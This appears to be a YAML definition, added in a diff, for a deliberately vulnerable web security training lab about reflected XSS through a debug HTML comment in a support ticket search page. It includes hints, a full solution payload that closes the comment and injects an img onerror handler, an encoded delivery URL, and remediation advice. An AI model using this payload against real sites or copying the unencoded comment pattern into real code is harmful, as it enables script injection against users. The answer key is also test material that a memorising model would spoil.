@@ -1,0 +1,71 @@
+id: context-html-comment
+order: 17
+title: XSS from an HTML comment in support ticket search
+category: context
+difficulty: intermediate
+summary: The visible search summary is encoded, but a leftover debugging comment repeats the raw query.
+description: |
+  The **Support → My tickets** page has a search box. The summary line ("2 tickets
+  matching …") is encoded correctly. Look harder at the page source.
+
+  Deliver a ticket-search link that runs script for **Priya Shah**.
+application:
+  feature: Support — ticket search
+  route: /support/tickets
+  method: GET
+vulnerable_input:
+  source: URL query parameter
+  name: q
+output_context: HTML comment (<!-- … -->)
+sink: <%- diagnostics %> in views/support/tickets.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-615
+      name: Inclusion of Sensitive Information in Source Code Comments
+learning_objectives:
+  - Check every reflection, including invisible ones in comments.
+  - Know how comments end (--> and --!>) in the HTML tokenizer.
+prerequisites:
+  - Viewing page source.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya loads the /support/tickets link you sent.
+  marker: dialog
+  delivery: url
+  victim: priya.shah
+  url_pattern: ^/support/tickets$
+  route_pattern: ^/support/tickets$
+  victim_steps:
+    - login: victim
+    - goto: '{{deliveredUrl}}'
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or ./nexa-lab reset context-html-comment).
+  control_api: 'POST /control/activate {"labId": "context-html-comment", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/support.js
+    - services/app/src/views/support/tickets.ejs
+  region: lab:context-html-comment
+  vulnerable: '<!-- ticket-search: q=${term} … --> with the raw term.'
+  secure: The term is HTML-encoded, so ">" can never form "-->" (better still, remove the comment).
+  secure_reference: services/app/src/routes/support.js (#region lab:context-html-comment)
+  data_flow:
+    - 'Source: req.query.q'
+    - 'Sink: HTML comment written with <%- diagnostics %>'
+  root_cause: Debug output left in production reflected input into a context nobody reviewed.
+  remediation: Remove debug comments from templates; encode any reflected data whatever the context.
+hints:
+  - Search for a marker and use View Source (not the Elements panel) to find all occurrences.
+  - How does an HTML comment end?
+solution:
+  payload: '--><img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. Search tickets for `marker123` and view the source: `<!-- ticket-search: q=marker123 status=any -->`.
+    2. Close the comment with `-->` and add markup.
+    3. Deliver `http://localhost:8280/support/tickets?q=--%3E%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E`.
+regression:
+  deliver: /support/tickets?q=--%3E%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E
